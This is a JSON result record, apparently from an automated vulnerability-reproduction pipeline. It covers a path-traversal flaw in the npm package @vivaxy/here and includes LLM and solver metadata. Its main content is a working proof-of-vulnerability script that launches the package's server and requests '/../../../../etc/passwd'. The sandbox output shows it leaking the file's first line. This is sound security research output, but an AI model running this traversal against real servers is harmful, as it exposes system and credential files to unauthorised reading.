@@ -1,0 +1,40 @@
+{
+  "cve_id": "GHSA-m4vv-p6fq-jhqp",
+  "package": "@vivaxy/here",
+  "vuln_type": "path_traversal",
+  "dte_duration_s": 264.41,
+  "dte_timed_out": false,
+  "dte_joern_timeout_s": 1800,
+  "cwe": "CWE-22",
+  "sigma_count": 8,
+  "pi_count": 0,
+  "delta_count": 1,
+  "delta_preview": [
+    "if (!fullRequestPath.startsWith(directory)) {"
+  ],
+  "strategy": "PathTraversalStrategy",
+  "z3_sat": true,
+  "z3_model": {
+    "path": "../"
+  },
+  "llm_model": "openai/gpt-oss-120b:free",
+  "llm_attempts": 1,
+  "llm_latency_ms": 30079,
+  "llm_prompt_tokens": 2221,
+  "llm_completion_tokens": 867,
+  "llm_total_tokens": 3088,
+  "llm_cost": 0,
+  "pov_code": "// Auto-generated PoV skeleton for GHSA-m4vv-p6fq-jhqp (CWE-22)\n// Package: @vivaxy/here (shape=cli \u2014 spawn binary + HTTP probe; see method.md \u00a72.5.2 F1)\nconst fs = require('fs');\nconst path = require('path');\nconst http = require('http');\nconst { spawn } = require('child_process');\n\nlet leaked = \"\";\nlet done = false;\n\nfunction finish(reason) {\n    if (done) return;\n    done = true;\n    if (String(leaked).includes(\"root:\")) {\n        console.log(\"DELTATAINT_TRIGGERED\");\n        console.log(String(leaked).split(\"\\n\")[0]);\n    } else {\n        console.log(\"no_trigger:\" + reason);\n    }\n    try { child && child.kill('SIGKILL'); } catch (e) {}\n    process.exit(0);\n}\n\n// Locate the package's bin entrypoint. ``bin`` may be a string OR an object\n// keyed by command name; pick the first executable either way.\nconst pkgRoot = path.dirname(require.resolve('@vivaxy/here/package.json'));\nconst pkgJson = JSON.parse(fs.readFileSync(path.join(pkgRoot, 'package.json'), 'utf8'));\nlet binPath = null;\nif (typeof pkgJson.bin === 'string') {\n    binPath = path.join(pkgRoot, pkgJson.bin);\n} else if (pkgJson.bin && typeof pkgJson.bin === 'object') {\n    const first = Object.values(pkgJson.bin)[0];\n    if (typeof first === 'string') binPath = path.join(pkgRoot, first);\n}\nif (!binPath && pkgJson.main) {\n    binPath = path.join(pkgRoot, pkgJson.main);\n}\nif (!binPath) { finish(\"no_bin_resolved\"); return; }\n\n// Spawn the CLI in a temp directory we control so it serves a known root.\n// The traversal payload then has to escape that root to reach /etc/passwd.\nconst cwd = '/tmp';\nconst child = spawn(process.execPath, [binPath], {\n    cwd,\n    env: { ...process.env, PORT: '3000' },\n    stdio: ['ignore', 'pipe', 'pipe'],\n});\n\nlet stdoutBuf = \"\";\nchild.stdout.on('data', (chunk) => {\n    stdoutBuf += chunk.toString();\n    if (!probed && /listening|started|server.*on|\\b3000\\b/i.test(stdoutBuf)) {\n        probed = true;\n        probe();\n    }\n});\nchild.stderr.on('data', () => { /* swallow */ });\nchild.on('error', (err) => finish(\"spawn_error:\" + err.code));\nchild.on('exit', () => { if (!done) finish(\"child_exited\"); });\n\nlet probed = false;\nfunction probe() {\n    // Give the server one extra tick to actually bind() before connecting.\n    setTimeout(() => {\n        const req = http.request({\n            host: '127.0.0.1', port: 3000, method: 'GET',\n            path: '/../../../../etc/passwd',\n        }, (res) => {\n            res.on('data', (b) => { leaked += b.toString(); });\n            res.on('end', () => finish(\"http_done\"));\n        });\n        req.on('error', (err) => finish(\"http_error:\" + err.code));\n        req.end();\n    }, 100);\n}\n\n// Hard deadline: if the server never starts listening, give up so we don't\n// hit the sandbox's 10 s container timeout.\nsetTimeout(() => finish(\"startup_timeout\"), 5000);",
+  "sandbox_image": "deltapov-sandbox:vivaxy-here-3.1.0",
+  "sandbox_exit_code": 0,
+  "sandbox_duration_s": 2.9777,
+  "sandbox_timed_out": false,
+  "sandbox_stdout_tail": "DELTATAINT_TRIGGERED\nroot:x:0:0:root:/root:/bin/sh\n",
+  "sandbox_stderr_tail": "",
+  "success": true,
+  "failure_class": null,
+  "reason": "strategy oracle matched success marker",
+  "run_ts": "2026-06-05T21:22:57Z",
+  "batch_id": "20260606_013020",
+  "batch_label": "batch-013"
+}
